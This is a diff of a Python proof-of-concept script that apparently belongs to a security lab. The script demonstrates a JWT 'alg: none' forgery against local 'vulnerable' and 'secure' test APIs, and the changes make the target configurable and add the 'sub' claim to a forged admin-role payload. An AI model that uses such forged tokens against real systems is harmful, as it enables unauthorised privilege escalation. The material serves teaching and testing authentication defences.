@@ -24,9 +24,13 @@ Then:
 import base64
 import json
 
+import os
+
 import requests
 
-BASE_URL = "http://127.0.0.1:5050"
+# Target defaults to the vulnerable API (5050). For the secure API:
+#   TARGET_URL=http://127.0.0.1:5051 python <script>
+BASE_URL = os.environ.get("TARGET_URL", "http://127.0.0.1:5050")
 
 
 def b64url_encode(data: bytes) -> str:
@@ -50,7 +54,7 @@ def main():
     )
     print(f"    POST /login -> status {resp.status_code}")
     print(f"    body: {resp.text}")
-    real_token = resp.json()["token"]
+    real_token = resp.json().get("token") or resp.json().get("access_token")
 
     print("\n[*] Step 2: confirming the real user token CANNOT access /admin")
     resp = requests.get(
@@ -61,7 +65,7 @@ def main():
     print(f"    body: {resp.text}")
 
     print("\n[*] Step 3: forging a token with role tampered to 'admin'")
-    forged_payload = {"username": "alice", "role": "admin"}
+    forged_payload = {"sub": "alice", "username": "alice", "role": "admin"}
     forged_token = build_alg_none_token(forged_payload)
     print(f"    forged payload: {forged_payload}")
     print(f"    forged token: {forged_token}")
